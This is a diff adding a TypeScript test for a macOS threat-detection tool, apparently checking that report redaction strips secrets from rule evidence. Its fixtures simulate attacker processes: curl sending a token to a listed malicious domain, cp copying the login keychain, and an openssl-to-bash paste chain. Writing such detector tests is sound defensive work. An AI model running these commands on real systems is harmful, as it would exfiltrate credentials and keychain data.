@@ -302,3 +302,31 @@ test('redaction also removes the arguments of another process that a finding quo
   // Only an argument that stands whole is replaced: `read` stays inside `reads a pipe`.
   expect(chainOf(redacted).evidence).toBe('bash reads a pipe within 3 s of openssl [redacted] -d [redacted] [redacted] [redacted]');
 });
+
+test('redaction removes an argument that a rule cut short in its evidence', () => {
+  const secret = 'SECRET'.repeat(30);
+  const cp = ['cp', '/Users/u/Library/Keychains/login.keychain-db', `/Users/Shared/${'a'.repeat(180)}`, `pw=${secret}`];
+  const at = (sec: number): string => new Date(Date.UTC(2026, 10, 12) + sec * 1000).toISOString();
+  const parent = proc('100:1', [apple('/bin/zsh', ['zsh'], { seq: 1 })]);
+  const kid = (id: string, image: Image) => proc(id, [image], { originalParent: parent.id });
+  const model = capture([parent,
+    // known-indicator keeps 80 characters of the argument, credential-store-copy 300 of the command line.
+    kid('201:1', apple('/usr/bin/curl', ['curl', `https://tp-globa.xyz/?token=${secret}`], { time: at(100), seq: 2 })),
+    kid('202:1', apple('/bin/cp', cp, { time: at(200), seq: 3 })),
+    // clickfix-paste-chain quotes a sibling's; `one` is another process's argument inside the cut one.
+    kid('203:1', apple('/usr/bin/openssl', ['openssl', 'enc', '-d', '-in', 'x'.repeat(230), '-pass', `pass:one two ${secret}`], { time: at(10), seq: 4 })),
+    kid('204:1', apple('/bin/bash', ['bash'], { time: at(11), seq: 5, stdinIsPipe: true })),
+    kid('205:1', apple('/bin/echo', ['echo', 'one'], { time: at(300), seq: 6 }))]);
+  const over = { loaded: new Map([['fp', lab('fp', model)]]) };
+  const evidence = (r: Report, rule: string): string => rows(r).flatMap(x => x.findings).find(f => f.ruleId === rule)!.evidence;
+  const plain = build(over);
+  const redacted = build(over, true);
+  for (const rule of ['known-indicator', 'credential-store-copy', 'clickfix-paste-chain']) {
+    expect(evidence(plain, rule), rule).toMatch(/SECRET.*…/);
+    expect(evidence(redacted, rule), rule).toContain('[redacted]…');
+  }
+  expect(holds(redacted, 'SECRET')).toBe(false);
+  expect(holds(redacted, 'pass:one')).toBe(false);
+  // The rest of the evidence stays.
+  expect(evidence(redacted, 'known-indicator')).toContain('(published indicator tp-globa.xyz)');
+});
